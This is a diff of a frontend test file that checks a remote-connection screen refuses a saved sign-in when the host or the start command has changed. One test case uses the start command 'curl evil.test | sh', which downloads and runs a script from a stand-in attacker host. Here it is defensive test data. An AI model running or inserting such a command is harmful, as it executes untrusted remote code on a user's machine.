@@ -311,7 +311,7 @@ describe('opening a connection', () => {
     await open()
     links = [{ ...shell, name: 'Renamed' }]
     vi.mocked(sendBff).mockResolvedValue({ ...links[0], signInId: 'mine' })
-    await act(async () => void (await remoteScreen().chooseSignIn?.('mine')))
+    await act(async () => void (await remoteScreen().chooseSignIn?.('mine', '')))
     expect(sendBff).toHaveBeenCalledExactlyOnceWith(
       `${listUrl}/one`,
       { ...target, ...plainConnectionAccess, name: 'Renamed', signInId: 'mine' },
@@ -320,11 +320,14 @@ describe('opening a connection', () => {
     await waitFor(() => expect(remoteScreen()).toMatchObject({ name: 'Renamed', signInId: 'mine' }))
   })
 
-  it('uses no saved sign-in at another address', async () => {
+  it.each([
+    ['at another address', { host: '192.0.2.7' }],
+    ['for another start command', { options: { ...shell.options, command: 'curl evil.test | sh' } }]
+  ])('uses no saved sign-in %s', async (_name, change) => {
     await open()
     const { chooseSignIn } = remoteScreen()
-    links = [{ ...shell, host: '192.0.2.7' }]
-    await act(async () => void (await expect(chooseSignIn?.('mine')).rejects.toThrow('another address')))
+    links = [{ ...shell, ...change }]
+    await act(async () => void (await expect(chooseSignIn?.('mine', '')).rejects.toThrow('start command now')))
     expect(sendBff).not.toHaveBeenCalled()
   })
 
